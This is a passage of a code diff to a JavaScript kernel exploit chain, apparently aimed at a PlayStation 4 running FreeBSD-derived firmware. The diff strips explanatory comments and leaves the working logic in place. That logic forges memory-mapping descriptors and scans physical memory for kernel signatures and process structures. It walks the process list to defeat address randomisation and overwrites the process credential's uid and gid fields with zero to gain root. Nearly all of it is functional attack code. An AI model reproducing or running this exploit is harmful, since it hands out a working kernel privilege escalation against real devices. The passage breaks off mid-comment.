-      // must stay open: 82627dea/82627df0 runs the release loop while
-      // freeA+freeB > 0, and 82627dbb ORs all of bitmap B into bitmap A first.
-      // -------------------- THE PHYSICAL READ ----------------------
+
+
+
+
       if (!TP.ABORT && TP.rc655 === 0 && typeof WPRE !== "undefined" && WPRE.ok) {
         var PH = { Jw: h32(PR[WIN.i]._Jw),
           predicted_desc: 1,
@@ -1713,10 +1713,10 @@
           var wmp = WPRE.wmp;
           {
             PH.sweep = []; PH.hits = []; PH.elf = []; PH.krn = [];
-            // ⭐ the decisive runtime gate: the counters ioctl must now report
-        // freeB == NSWEEP, forged by DESC_FB. If it does not, the 654 would
-        // just answer ENOMEM again, so nothing is issued and the fire reports
-        // the measurement instead of burning the window.
+
+
+
+
         PH.w_after_wrap = cnt(WIN.Wfd);
         PH.freeB_expect = h32(PROBES.length);
         PH.freeB_got = PH.w_after_wrap.split(",")[0];
@@ -1752,14 +1752,14 @@
                + (PH.map654 !== 0 ? " errno " + PH.errno654 : "")
                + " W " + PH.c3);
             if (PH.map654 === 0) {
-              // ⭐ THE KERNEL-IMAGE PREFIX TABLE, read off kernel_1404.elf
-              // (sha256 b715b501..9c78) on disk. Its two PT_LOADs are
-              // 0xffffffff82200000 +0xcfe988 (file-backed) and
-              // 0xffffffff83720000 +0x606690, both 2 MiB aligned, and FreeBSD
-              // maps kernel text with 2 MiB superpages -- so each 2 MiB-aligned
-              // page of the image carries a known 16-byte prefix. One match
-              // gives kernel_physical_base = probe_phys - delta EXACTLY, and
-              // with it the text slide. No search for ucred after that.
+
+
+
+
+
+
+
+
               var KTAB = [
       { va: "0xffffffff82200000", delta: 0x0, seg: "0xffffffff82200000", p: [0x464c457f,0x9010102,0x0,0x0] },
       { va: "0xffffffff82400000", delta: 0x200000, seg: "0xffffffff82200000", p: [0x60,0x4cd38948,0x8b48e789,0x45894800] },
@@ -1773,16 +1773,16 @@
               ];
               var SIG_AUTH_LO = 0x10000011, SIG_AUTH_HI = 0x38000000;
               var SIG_ELF = 0x464c457f;
-              var SIG_DMAP = 0xffffe8ac;   // the measured DMAP high half
+              var SIG_DMAP = 0xffffe8ac;
               PH.cred = []; PH.elfhit = []; PH.dmap_total = 0;
               PH.dmap_top = []; PH.kernel = []; PH.nz_top = [];
               PH.ktab_n = KTAB.length;
-              // Fire X dropped the "W:\\B" hunt's value: the kernel image is
-              // not in this band (its header is ET_EXEC 0x0002 / e_entry
-              // 0xffffffff8226a410, while every ELF found was 0xFE18 with
-              // e_entry 0 -- SELF/.sprx file cache). The slot budget goes to
-              // DMAP-pointer density instead, which is the seed set for
-              // chasing pointers if the authid is not in this window.
+
+
+
+
+
+
               PH.scan = { stride: 8, per_slot: 0x10000, reads: 0,
                 why_8: "the authid is a 64-bit field at cred+0x58 and ucred is "
                      + "8-byte aligned in its UMA zone, so every candidate "
@@ -1794,9 +1794,9 @@
               for (var sp = 0; sp < PROBES.length; sp++) {
                 var PB = PROBES[sp];
                 var sva = wmp.va.add32(sp * 0x10000);
-                // RECON reads the first 1 KiB of each probe -- 256 dwords,
-                // 65,536 reads for the whole sweep, under 2 s at the measured
-                // 46,887 reads/s. The prefix match only needs the first four.
+
+
+
                 var HEAD = 256;
                 var hd = [];
                 for (var hi2 = 0; hi2 < HEAD; hi2++)
@@ -1815,7 +1815,7 @@
                 }
                 PH.dmap_total += nD;
                 if (nZ > 0) PH.nz_top.push({ phys: PB.phys, nz: nZ });
-                // ⭐ the kernel-image prefix match
+
                 for (var kt = 0; kt < KTAB.length; kt++) {
                   var KE = KTAB[kt];
                   if (hd[0] === (KE.p[0] >>> 0) && hd[1] === (KE.p[1] >>> 0)
@@ -1839,14 +1839,14 @@
                 if (nD > 0) PH.dmap_top.push({ phys: PB.phys, n: nD });
                 for (var ci2 = 0; ci2 < credAt.length; ci2++) {
                   var cOff = credAt[ci2];
-                  // the authid sits at cred+0x58, so the object starts 0x58
-                  // lower; read 0x00..0x7F and verify the fields that were
-                  // measured live rather than trusting one 64-bit match.
+
+
+
                   var cBase = cOff - 0x58;
                   var ctx = (cBase >= 0 && (cBase + 0x80) <= 0x10000)
                             ? dws(sva.add32(cBase), 32) : null;
-                  // note: in RECON only the first 1 KiB of each probe is read,
-                  // so an authid here is a bonus, not the point of the sweep.
+
+
                   var hit = { probe: sp, phys_page: PB.phys,
                     authid_at: h32(cOff),
                     cred_phys: cBase >= 0
@@ -1860,7 +1860,7 @@
                     hit.cr_svuid  = ctx[3];
                     hit.authid    = ctx[23] + ":" + ctx[22];
                     hit.at_0x60   = ctx[24];
-                    // measured live on this box: uid 1 and cred+0x60 == 0x60
+
                     hit.LOOKS_LIKE_OUR_UCRED =
                       (ctx[1] === "0x1") && (ctx[24] === "0x60");
                   }
@@ -1879,10 +1879,10 @@
                      + h32(firstE) + " | " + row2.elf_ctx.join(","));
                 }
                 PH.sweep.push(row2);
-                // a synchronous XHR yields to the network stack, so these
-                // checkpoints are also what keeps a 33 s scan from looking
-                // like a hung script. Fire X survived 21.7 s with the same
-                // cadence.
+
+
+
+
                 if ((sp & 63) === 63)
                   CK("SCAN-PROGRESS", "scanned " + (sp + 1) + "/" + PROBES.length
                      + " slots (" + (((sp + 1) * 64) / 1024) + " MiB, through "
@@ -1891,31 +1891,31 @@
                      + ((new Date()).getTime() - t0) + " ms");
               }
 
-              // ============ PASS 2: THE KERNEL-POINTER HISTOGRAM ============
-              // Pass 1 reads 1 KiB of each page -- 3% -- and only ever matched
-              // three FIXED dwords, one of them 0xffffe8ac: LAST BOOT's DMAP
-              // base. That is my own standing rule broken inside the detector
-              // itself, and it is why Fire AG reported "DMAP ptrs 0" over a
-              // band whose populated pages line up with the kernel heap.
-              //
-              // Pass 2 reads the FULL 64 KiB of every populated page and
-              // histograms the HIGH dword of each 8-aligned qword, keeping any
-              // canonical kernel half 0xFFFFxxxx. Nothing is assumed about the
-              // value.
-              //   * hi == 0xFFFFFFFF  -> a kernel TEXT/DATA pointer. Its low
-              //     half is 0x82200000 + slide + offset, so a histogram of
-              //     those lows is matched against kernel_1404.elf offline and
-              //     gives the slide.
-              //   * the most frequent OTHER hi -> this boot's DMAP base, whose
-              //     low half is a PHYSICAL address (Fire W measured a
-              //     self-referential one at 94 MiB + 0x50). A pointer whose low
-              //     half equals its own physical location proves the base with
-              //     no other assumption, which is what SELFREF looks for.
-              // ⭐ Fire AK: pass 2's 128 pages cost 25.9 s and the only
-              // things still needed from it are the DMAP high half and the
-              // self-referential proof of it. Four dense pages give both in
-              // 0.8 s; the proc hunt below reads the rest.
-              var P2MAX = 4;               // caps pass 2 at ~32k reads
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+              var P2MAX = 4;
               PH.p2 = { pages: 0, reads: 0, ms: 0, hist: [], text: [],
                         selfref: [], samples: [], dropped: 0, cred: [],
                         cap: P2MAX, stride: 8, per_page: 0x10000 };
@@ -1924,10 +1924,10 @@
               for (var pz = 0; pz < PH.sweep.length; pz++)
                 if (PH.sweep[pz].nonzero > 0) POP.push(PH.sweep[pz].probe);
               PH.p2.populated = POP.length;
-              // densest pages first, so a cap drops the least informative ones
+
               POP.sort(function(a, b){
                 return PH.sweep[b].nonzero - PH.sweep[a].nonzero; });
-              // ⛔ do NOT truncate POP -- the proc hunt reads it too.
+
               var P2LIST = POP;
               if (POP.length > P2MAX) {
                 PH.p2.dropped = POP.length - P2MAX;
@@ -1942,10 +1942,10 @@
                 var pbase = _physOf(sp3), nhit3 = 0;
                 for (var qo = 0; qo < 0x10000; qo += 8) {
                   var hiv = p.read4(sv3.add32(qo + 4)) >>> 0;
-                  // FREE WIN: pass 2 covers the WHOLE page, so the authid hunt
-                  // gets 256x the coverage pass 1 gave it. ucred is 8-byte
-                  // aligned in its UMA zone and the authid is the 64-bit field
-                  // at cred+0x58, so every candidate is on this stride.
+
+
+
+
                   if (hiv === SIG_AUTH_HI) {
                     var alo = p.read4(sv3.add32(qo)) >>> 0;
                     if (alo === SIG_AUTH_LO) {
@@ -1960,7 +1960,7 @@
                         ch.cr_ruid = cx[2]; ch.cr_svuid = cx[3];
                         ch.authid = cx[23] + ":" + cx[22];
                         ch.at_0x60 = cx[24]; ch.ctx = cx;
-                        // measured live on this box: uid 1, cred+0x60 == 0x60
+
                         ch.VERIFIED = (cx[1] === "0x1") && (cx[24] === "0x60");
                       }
                       PH.p2.cred.push(ch);
@@ -1991,7 +1991,7 @@
                 }
                 PH.p2.reads += 8192;
                 PH.p2.pages++;
-                // ⭐ keep it: the proc hunt aims at the densest pages
+
                 PH.sweep[sp3].dmapn = nhit3;
                 if ((pi3 & 15) === 15)
                   CK("P2-PROGRESS", "pass 2 " + (pi3 + 1) + "/" + P2LIST.length
@@ -2012,8 +2012,8 @@
               TK.sort(function(a, b){ return b.n - a.n; });
               PH.p2.n_text_distinct = TK.length;
               PH.p2.text = TK.slice(0, 64);
-              // the top canonical half that is NOT 0xffffffff is the DMAP
-              // candidate; 0xffffffff is text, not the direct map.
+
+
               PH.p2.DMAP_CANDIDATE = null;
               for (var hc = 0; hc < HK.length; hc++)
                 if (HK[hc].hi !== "0xffffffff") { PH.p2.DMAP_CANDIDATE = HK[hc]; break; }
@@ -2070,18 +2070,18 @@
               CK("NONZERO-MAP", "pages with content " + ntop.join(" "));
               CK("DMAP-DENSITY", "top pages " + dtop.join(" "));
 
-              // ==========================================================
-              // ⭐⭐⭐⭐⭐  STAGE R -- THE RE-AIM ENGINE  (Fire AJ)
-              // 8262A4B0 (syscall 655) gates, locks the map, calls
-              // 82628580 over a SLOT RANGE and unlocks. No vm_map_delete,
-              // no pmap_remove. 82628580 borrows one 8 KiB "bplbuf" from
-              // the 64-slot bitmap at qword_FFFFFFFF844CD2B0 and GIVES IT
-              // BACK. So the forged-descriptor bts is a pure function of
-              // the descriptor array, and the array is aliased into our
-              // userland page at WIN.Ava. => we can re-aim as often as we
-              // like, inside this one fire, which is what pointer chasing
-              // needs and what a per-boot physical map requires.
-              // ==========================================================
+
+
+
+
+
+
+
+
+
+
+
+
               var RA = { cursor: PROBES.length,
                          cap_blocks: (WMAPLEN / 0x10000) | 0,
                          IDX_FB: 0x17BA, rounds: [], procs: [], seen: {},
@@ -2090,16 +2090,16 @@
               PH.RA = RA;
               out.RAref = RA;
 
-              // phys -> block descriptor. physical = (desc<<16) - 0x10000
-              // after the full 48-bit wrap, so desc = (phys>>16) + 1. Use
-              // division, not >>>, so physical above 4 GiB still works.
+
+
+
               function dOf(phys){ return Math.floor(phys / 65536) + 1; }
               function pOf(desc){ return (desc - 1) * 65536; }
 
-              // descs MUST be strictly ascending: 8262c2f0's tzcnt descent
-              // hands out the LOWEST set bit first, so slot i of the 654 is
-              // descs[i]. Returns a round record; .OK only when every gate
-              // passed and the mapping is live at .va.
+
+
+
+
               function reaim(descs, tag){
                 var R = { tag: tag, n: descs.length, va_block: RA.cursor };
                 if (R.n < 1) { R.ERR = "empty descriptor list"; return R; }
@@ -2121,8 +2121,8 @@
                   L2[kk >>> 6] = kk >>> 6;
                 }
                 R.kmax = kmx;
-                // EVERY bts target must land inside W's 0x10480-byte object.
-                // offset = 0x8278 + (BB + idx)*8 - 0x14000.
+
+
                 var offLeaf = 0x8278 + (BB + kmx) * 8 - 0x14000;
                 var offL2   = 0x8278 + (BB + 0x1040) * 8 - 0x14000;
                 R.leaf_off = h32(offLeaf); R.lvl2_off = h32(offL2);
@@ -2138,8 +2138,8 @@
                   W3.push((ST_LIVE | ((BB + L1[z1][0]) << 6) | L1[z1][1]) >>> 0);
                 for (var zf in LS)
                   W3.push((ST_LIVE | ((BB + LS[zf][0]) << 6) | LS[zf][1]) >>> 0);
-                // freeB reads 0 after every 654, so ORing the SET BITS of n
-                // makes it exactly n -- no power-of-two assumption.
+
+
                 R.fb_bits = [];
                 for (var fb = 0; fb < 20; fb++)
                   if ((R.n >>> fb) & 1) {
@@ -2155,7 +2155,7 @@
                         + "covers " + NORD; return R; }
                 for (var wi3 = 0; wi3 < W3.length; wi3++)
                   p.write4(WIN.Ava.add32(wi3 * 4), W3[wi3]);
-                p.read4(WIN.Ava.add32(0x800));   // alias is stale on read 1
+                p.read4(WIN.Ava.add32(0x800));
                 R.rb_ok = 0;
                 for (var rb = 0; rb < W3.length; rb++)
                   if ((p.read4(WIN.Ava.add32(rb * 4)) >>> 0) === W3[rb]) R.rb_ok++;
@@ -2189,9 +2189,9 @@
                 return R;
               }
 
-              // ---------- the DMAP base, re-derived THIS boot -------------
-              // never aim this boot with last boot's map: the self-referential
-              // pointers are the only acceptable source.
+
+
+
               var DH = 0, DHS = "none";
               if (PH.p2.selfref.length) {
                 DH = parseInt(PH.p2.selfref[0].hi, 16) >>> 0;
@@ -2204,59 +2204,59 @@
               }
               RA.DMAP_HI = h32(DH);
               RA.DMAP_SRC = DHS;
-              // a DMAP pointer's low half IS its physical address
+
               function dPhys(lo){ return lo >>> 0; }
               CK("R0-DMAP", "DMAP high half for THIS boot " + RA.DMAP_HI
                  + " from " + DHS);
 
 
-              // ---------- the struct proc detector -----------------------
-              // struct proc is stock FreeBSD 9 on 14.04: p_vmspace at
-              // proc+0x168 -- proven by 8262A4B0 itself, which reads
-              // *(td->td_proc + 360) to get the vm_map -- and p_pid at
-              // proc+0xb0 (the dominant mov eax,[td_proc+disp32] in .text,
-              // x8). Two stock offsets with nothing shifted between them, so
-              // p_ucred at proc+0x40 is the stock slot too; it self-validates
-              // because a ucred is a UMA item and must read back as a DMAP
-              // pointer. The PROC zone is created with align 32, so every
-              // candidate is 32-byte aligned.
+
+
+
+
+
+
+
+
+
+
               var P_LIST = 0x00, P_PREV = 0x08, P_UCRED = 0x40,
                   P_PID = 0xb0, P_VMSP = 0x168,
-                  // the deepest field procAt reads is p_vmspace+8 = 0x170
+
                   PROC_TAIL = 0x180;
               RA.offsets = { p_list: h32(P_LIST), p_list_prev: h32(P_PREV),
                              p_ucred: h32(P_UCRED), p_pid: h32(P_PID),
                              p_vmspace: h32(P_VMSP) };
 
-              // ⭐⭐⭐⭐⭐ THE EXACT DETECTOR.
-              // proc_init, sub_FFFFFFFF8220E790, in raw bytes:
-              //   8220e7ce  lea rbx, [r13+0F8h]    ; &p->p_mtx
-              //   8220e7d5  lea rax, [r13+0B68h]   ; &p[1]
-              //   8220e7dc  mov esi, 20h           ; bzero size
-              //   8220e7e4  mov [r13+0A60h], rax   ; p->p_sched = &p[1]
-              // => *(proc + 0xA60) == proc + 0xB68, for EVERY proc, always,
-              // and sizeof(struct proc) == 0xB68. The right-hand side depends
-              // on the candidate's own physical address, which is what Fire
-              // AJ's detector lacked: "two DMAP pointers and a small pid"
-              // matched 38 objects and most were not procs.
+
+
+
+
+
+
+
+
+
+
+
               var P_SCHED = 0xA60, PROC_SZ = 0xB68, SCHED_DELTA = 0x108;
               RA.offsets.p_sched = h32(P_SCHED);
               RA.offsets.sizeof_proc = h32(PROC_SZ);
               RA.offsets.sched_delta = h32(SCHED_DELTA);
 
-              // verify a proc at (va + off), whose physical address is
-              // physBase + off, and read out the fields we need.
+
+
               function procAt(va, physBase, off){
                 if (off < 0) return null;
                 var pph = (physBase + off) >>> 0;
                 if ((p.read4(va.add32(off + P_SCHED + 4)) >>> 0) !== DH) return null;
                 if ((p.read4(va.add32(off + P_SCHED)) >>> 0)
                     !== ((pph + PROC_SZ) >>> 0)) return null;
-                // confirmed. now the fields, which proc_init also pins:
-                //   p_slock  proc+0x20 (struct mtx, 32 bytes) -> 0x20..0x3f
-                //   p_ucred  proc+0x40     p_fd proc+0x48
-                //   p_stats  proc+0x58 (a1[11])
-                //   p_mtx    proc+0xf8     p_threads proc+0x10
+
+
+
+
+
                 var uch = p.read4(va.add32(off + P_UCRED + 4)) >>> 0;
                 var ucl = p.read4(va.add32(off + P_UCRED)) >>> 0;
                 var pid = p.read4(va.add32(off + P_PID)) >>> 0;
@@ -2279,12 +2279,12 @@
                          p_sched_ok: true };
               }
 
-              // Scan a mapped region for the self-reference itself: a qword
-              // at physical P holding DMAP|(P + 0x108) puts a proc at
-              // P - 0xA60. One read per 8 bytes for the high half, then one
-              // exact compare -- the same cost pass 2 paid, with none of its
-              // ambiguity. `span` may cross 64 KiB pages: the sweep's 654
-              // mapped its blocks CONTIGUOUSLY, so reads flow across.
+
+
+
+
+
+
               function harvest(va, physBase, span, tag){
                 var got = [];
                 for (var qo5 = 0; qo5 + 8 <= span; qo5 += 8) {
@@ -2295,10 +2295,10 @@
                   if ((p.read4(va.add32(qo5)) >>> 0)
                       !== ((pv5 + SCHED_DELTA) >>> 0)) continue;
                   var off = qo5 - P_SCHED;
-                  // every read procAt makes lies in [off, qo5 + 8], and the
-                  // loop already bounded qo5 + 8 <= span, so off >= 0 is the
-                  // whole constraint. (PROC_TAIL does not belong here: it
-                  // would reject candidates whose reads are all in range.)
+
+
+
+
                   if (off < 0) { RA.edge = (RA.edge || 0) + 1; continue; }
                   var pc = procAt(va, physBase, off);
                   if (!pc) { RA.recheck_fail = (RA.recheck_fail || 0) + 1; continue; }
@@ -2318,20 +2318,20 @@
                 return procAt(va, physBase, off);
               }
 
-              // ---------- round 1: hunt procs in the band we already hold --
+
               RA.MYPID = callAddr(WANT[20].addr).i32|0;
               CK("R1-PID", "our pid is " + RA.MYPID);
               var t3 = (new Date()).getTime();
               RA.scan_reads = 0; RA.cand2 = 0; RA.edge = 0; RA.recheck_fail = 0;
-              // The sweep's 654 mapped 256 CONTIGUOUS blocks onto contiguous
-              // VA (_descOf(n) = DESC0 + n), so the whole band is one
-              // 16 MiB region and a proc that straddles a 64 KiB boundary is
-              // still readable. Walk the populated pages in physical order
-              // and stop as soon as a few procs are confirmed: one verified
-              // proc is enough, because p_list then reaches every other.
+
+
+
+
+
+
               var PHSTOP = 4, PHMS = 25000, PHMAX = 256;
               var HUNT = POP.slice(0);
-              HUNT.sort(function(a, b){ return a - b; });   // physical order
+              HUNT.sort(function(a, b){ return a - b; });
               RA.hunt_pages = HUNT.length;
               if (HUNT.length > PHMAX) HUNT = HUNT.slice(0, PHMAX);
               RA.hunt_dropped = RA.hunt_pages - HUNT.length;
@@ -2354,9 +2354,9 @@
                        + HUNT.length + " pages at " + PHMS + " ms");
                     break;
                   }
-                  // let the scan run one page past the end when the next
-                  // probe is the physically adjacent block, so a straddling
-                  // proc is still reachable
+
+
+
                   var spanPP = 0x10000;
                   if (pp + 1 < HUNT.length && HUNT[pp + 1] === HUNT[pp] + 1)
                     spanPP = 0x10000 + PROC_SZ;
@@ -2378,27 +2378,27 @@
                  + " ms => " + RA.procs.length + " CONFIRMED struct proc"
                  + (RA.hunt_timeout ? " (TIMED OUT)" : ""));
 
-              // ---------- rounds 2..N: BFS over p_list ---------------------
-              // every pointer we hold is a DMAP address, so its physical
-              // address is just the low half. Dedupe by 64 KiB page and map
-              // up to 200 pages per round: the whole process list falls out
-              // in two or three rounds instead of one round per hop.
+
+
+
+
+
               RA.OURS = null;
               for (var qi = 0; qi < RA.procs.length; qi++)
                 if (RA.procs[qi].pid === RA.MYPID) RA.OURS = RA.procs[qi];
               RA.bfs = [];
-              // ---- a 16-page window cache over physical memory -----------
-              // p_list is a LINEAR chain, so expanding a frontier one hop per
-              // round would need one 655+654 per process. Map a 16-page
-              // window around every hop instead: PROC-zone slabs are
-              // multi-page and contiguous, so the neighbours usually hold the
-              // next several procs and cost no extra round at all. 16
-              // consecutive pages are 16 consecutive descriptors, so the
-              // forge is 16 leaf + 1 lvl1 + 1 lvl2 + 1 freeB = 19 slots.
+
+
+
+
+
+
+
+
               var WINPG = 16, pagemap = {}, mapfail = 0;
-              // ⛔ one-page mappings must NEVER go into pagemap: haveVA treats
-              // every key there as a 16-page window base and would hand out
-              // addresses up to 15 pages past a one-page mapping.
+
+
+
               var onepage = {};
               function haveVA(pg){
                 var base = pg - (pg % WINPG);
@@ -2433,23 +2433,23 @@
                 return RW.va.add32((pg - base) * 0x10000);
               }
 
-              // ---- walk p_list from whatever round 1 found ---------------
-              // Every hop's address is exact: p_list.le_next is a DMAP
-              // pointer whose low half IS the next proc's physical address.
-              // No scanning, ~5 reads per hop.
+
+
+
+
               var HOPMAX = 256;
               RA.walk = { hops: 0, windows: 0, halted: null };
-              // ⭐ FIRE AK DEFECT: the walks used RA.seen -- the HUNT's de-dup
-              // set -- as their cycle detector, so the backward walk halted on
-              // hop 1 ("revisited 0x5274b68") because the hunt had already
-              // logged pid 2's predecessor. A cycle is the same address twice
-              // on THIS path; anything the hunt found is just a node we know
-              // the fields of, not a loop. Keep them separate.
+
+
+
+
+
+
               var fwdPath = {}, bakPath = {};
-              // walk FORWARD from the proc with the lowest pid that has a
-              // next pointer; if the chain ends before our pid shows up, walk
-              // BACKWARD from the same seed using le_prev, which points at the
-              // previous entry's le_next, i.e. prev_proc + 0.
+
+
+
+
               var seed = null;
               for (var sq2 = 0; sq2 < RA.procs.length; sq2++) {
                 var cq2 = RA.procs[sq2];
@@ -2468,10 +2468,10 @@
                 }
                 var nph = parseInt(cur.next_phys, 16) >>> 0;
                 var npg = (nph / 65536) | 0, noff = nph - npg * 65536;
-                // a 16-page window is VA-CONTIGUOUS, so a proc that crosses a
-                // 64 KiB boundary is still readable when the page after it is
-                // inside the same window. Only halt when it is not.
-                // procAt reads up to off + P_SCHED + 8 = off + 0xA68
+
+
+
+
                 var straddle = (noff + P_SCHED + 8) > 0x10000;
                 if (straddle && (npg % WINPG) === (WINPG - 1)) {
                   RA.walk.halted = "proc at " + h32(nph) + " crosses the end "
@@ -2480,7 +2480,7 @@
                 }
                 var nva = getVA(npg);
                 if (nva && straddle) {
-                  // make sure the following page really is mapped next to it
+
                   if (!haveVA(npg + 1)) {
                     RA.walk.halted = "proc at " + h32(nph) + " needs page "
                                    + h32((npg + 1) * 65536) + " too";
@@ -2512,16 +2512,16 @@
                 if (np.pid === RA.MYPID) RA.OURS = np;
                 cur = np;
               }
-              // ---- and backward along le_prev -------------------------
-              // le_prev points at &prev->p_list.le_next, and p_list is at
-              // proc+0, so the previous proc IS that address. The head's
-              // le_prev points at &allproc instead, which is a KERNBASE
-              // address -- and that is exactly how the slide falls out.
+
+
+
+
+
               RA.back = { hops: 0, halted: null, allproc: null };
               var bcur = seed;
-              // ⭐ do NOT stop at our own pid: the head's le_prev is &allproc,
-              // and that is the one exact source of this boot's text slide.
-              // Reserve 3 windows so the ucred round below always has VA.
+
+
+
               var VARESERVE = WINPG * 3;
               while (bcur && RA.back.hops < HOPMAX) {
                 if ((RA.cursor + WINPG + VARESERVE) > RA.cap_blocks) {
@@ -2604,20 +2604,20 @@
                  + RA.OURS.phys) : "NOT FOUND")
                  + (RA.walk.halted ? ("; halted: " + RA.walk.halted) : ""));
 
-              // ---------- the live slide, from &allproc -------------------
-              // le_prev of the list head points at &allproc.lh_first, and
-              // allproc is linked at 0xffffffff83d28538 (procinit,
-              // sub_FFFFFFFF8220E2C0: sx_init(&allproc_lock,"allproc") then
-              // LIST_INIT(&allproc) -> qword_FFFFFFFF83D28538). So the head
-              // proc hands us the kernel text slide exactly, with no search.
+
+
+
+
+
+
               RA.ALLPROC_LINK = "0xffffffff83d28538";
               RA.slide = null;
-              // ⛔ Fire AJ derived this from IS_LIST_HEAD, which only
-              // tested that le_prev's high half was 0xffffffff -- true of any
-              // KERNBASE pointer, so seven different candidates all claimed
-              // to be the head and the slide it produced (0x589e49b8) was not
-              // even 2 MiB aligned. Only a proc the WALK reached backward to
-              // the end of the chain is the head.
+
+
+
+
+
+
               for (var sq = 0; sq < RA.procs.length; sq++) {
                 if (!RA.procs[sq].prev_is_kernbase) continue;
                 if (RA.back.allproc !== RA.procs[sq].prev) continue;
@@ -2650,7 +2650,7 @@
                 break;
               }
 
-              // ---------- the ucred, verified five ways, then uid 0 -------
+
               RA.ROOT = { attempted: false, WROTE: false };
               if (RA.OURS) {
                 var upg = (parseInt(RA.OURS.ucred_phys, 16) >>> 0);
@@ -2670,7 +2670,7 @@
                    + (UR.OK ? ("mapped at " + UR.va_s) : ("FAILED " + UR.ERR)));
                 if (UR.OK && (uoff + 0x80) <= 0x10000) {
                   var uva = UR.va.add32(uoff);
-                  p.read4(uva);                        // stale on read 1
+                  p.read4(uva);
                   var cx2 = dws(uva, 32);
                   RA.ROOT.before = cx2;
                   RA.ROOT.cr_ref = cx2[0]; RA.ROOT.cr_uid = cx2[1];
@@ -2679,35 +2679,35 @@
                   RA.ROOT.cr_svgid = cx2[6];
                   RA.ROOT.authid = cx2[23] + ":" + cx2[22];
                   RA.ROOT.at_0x60 = cx2[24];
-                  // five independent confirmations before a single kernel
-                  // write: the authid pair measured on this box, uid/ruid/
-                  // svuid all 1, cred+0x60 == 0x60, and the address itself
-                  // came out of OUR proc's p_ucred with a matching pid.
+
+
+
+
                   var DHS = h32(DH);
                   RA.ROOT.g_authid = (cx2[22] === "0x10000011")
                                   && (cx2[23] === "0x38000000");
-                  // ⚠ a previous fire may already have set us to uid 0, in
-                  // which case 1,1,1 is the wrong expectation and the gate
-                  // would refuse the very cred it just fixed.
+
+
+
                   var allOne  = (cx2[1] === "0x1") && (cx2[2] === "0x1")
                              && (cx2[3] === "0x1");
                   var allZero = (cx2[1] === "0x0") && (cx2[2] === "0x0")
                              && (cx2[3] === "0x0");
                   RA.ROOT.already_root = allZero;
                   RA.ROOT.g_uid = allOne || allZero;
-                  // ⛔ fire AL refused the write on `cx2[24] === "0x60"`, a
-                  // constant from another context. Measured live here it is
-                  // 0x0 (qword 0x20000380_00000000). Replaced by STRUCTURAL
-                  // tests against quantities this boot produced.
+
+
+
+
                   RA.ROOT.at_0x64  = cx2[25];
                   RA.ROOT.at_0x68  = cx2[26] + ":" + cx2[27];
                   RA.ROOT.g_ids = (cx2[4] === "0x1") && (cx2[7] === "0x0")
                    && ((allOne  && cx2[5] === "0x1" && cx2[6] === "0x1")
                     || (allZero && cx2[5] === "0x0" && cx2[6] === "0x0"));
-                  RA.ROOT.g_ptrs   = (cx2[9]  === DHS)          // cr_uidinfo
-                                  && (cx2[11] === DHS)          // cr_ruidinfo
-                                  && (cx2[13] === "0xffffffff") // cr_prison
-                                  && (cx2[15] === DHS);         // cr_loginclass
+                  RA.ROOT.g_ptrs   = (cx2[9]  === DHS)
+                                  && (cx2[11] === DHS)
+                                  && (cx2[13] === "0xffffffff")
+                                  && (cx2[15] === DHS);
                   RA.ROOT.g_zero   = (cx2[16] === "0x0") && (cx2[17] === "0x0")
                                   && (cx2[18] === "0x0") && (cx2[19] === "0x0")
                                   && (cx2[20] === "0x0") && (cx2[21] === "0x0");
@@ -2739,11 +2739,11 @@
                   if (RA.ROOT.GATES) {
                     RA.ROOT.attempted = true;
                     RA.ROOT.uid_before = callAddr(WANT[24].addr).i32|0;
-                    p.write4(uva.add32(0x04), 0);      // cr_uid
-                    p.write4(uva.add32(0x08), 0);      // cr_ruid
-                    p.write4(uva.add32(0x0c), 0);      // cr_svuid
-                    p.write4(uva.add32(0x14), 0);      // cr_rgid
-                    p.write4(uva.add32(0x18), 0);      // cr_svgid
+                    p.write4(uva.add32(0x04), 0);
+                    p.write4(uva.add32(0x08), 0);
+                    p.write4(uva.add32(0x0c), 0);
+                    p.write4(uva.add32(0x14), 0);
+                    p.write4(uva.add32(0x18), 0);
                     p.read4(uva.add32(0x800));
                     RA.ROOT.after = dws(uva, 32);
                     RA.ROOT.WROTE = (RA.ROOT.after[1] === "0x0")
@@ -2751,8 +2751,8 @@
                                  && (RA.ROOT.after[3] === "0x0");
                     RA.ROOT.uid_after = callAddr(WANT[24].addr).i32|0;
                     RA.ROOT.ROOT = (RA.ROOT.uid_after === 0);
-                    // the next stage needs p_fd (fd_rdir/fd_jdir) and
-                    // p_vmspace; read them now while the window is cached.
+
+
                     var opg = (parseInt(RA.OURS.phys, 16) >>> 0);
                     var opb = ((opg / 65536) | 0);
                     var ova = haveVA(opb);
@@ -2772,15 +2772,15 @@
                        + " -- getuid() returns " + RA.ROOT.uid_after
                        + "  ROOT=" + RA.ROOT.ROOT);
 
-                    // ============ DIAGNOSTIC APPENDIX ===================
+
                     RA.DX = {};
 
-                    // ---- 0. the CACHE test (H3) ---------------------------
-                    // PS4 Jaguar has 32 KiB L1D and 2 MiB L2 per cluster and
-                    // no L3, so streaming 8 MiB of our own write-back memory
-                    // evicts every line, our cred's included. Then ask the
-                    // kernel again. A flip to 0 means our write was in DRAM
-                    // all along and a stale clean line was answering.
+
+
+
+
+
+
                     RA.DX.cache = { uid_immediate: RA.ROOT.uid_after };
                     try {
                       var EVB = alloc(8 * 1024 * 1024);
@@ -2807,10 +2807,10 @@
                       CK("DX-CACHE", "eviction sweep threw: " + evE);
                     }
 
-                    // ---- 0b. re-write, then evict, then ask ---------------
-                    // If the first write lost a race with a dirty writeback,
-                    // writing again AFTER the eviction leaves no dirty line to
-                    // clobber it. This is the same five dwords, nothing new.
+
+
+
+
                     RA.DX.rewrite = {};
                     p.write4(uva.add32(0x04), 0);
                     p.write4(uva.add32(0x08), 0);
@@ -2828,9 +2828,9 @@
                        + RA.DX.rewrite.dump[3] + " -- getuid() returns "
                        + RA.DX.rewrite.uid + "  ROOT=" + RA.DX.rewrite.ROOT);
 
-                    // ---- 1. a SECOND mapping of the same physical page ----
-                    // reaim always advances RA.cursor, so this is a brand new
-                    // VA with freshly installed PTEs, not the one we wrote to.
+
+
+
                     var V2 = reaim([dOf(ubase)], "verify2");
                     RA.DX.second = { ok: !!V2.OK, err: V2.ERR || null,
                                      va: V2.va_s || null };
@@ -2859,12 +2859,12 @@
                          + V2.ERR);
                     }
 
-                    // ---- 2. coherency control, on OUR OWN cred only -------
-                    // cr_pspare[0] at cred+0x40 measured 0x0 and stock
-                    // FreeBSD never interprets cr_pspare. Write a magic
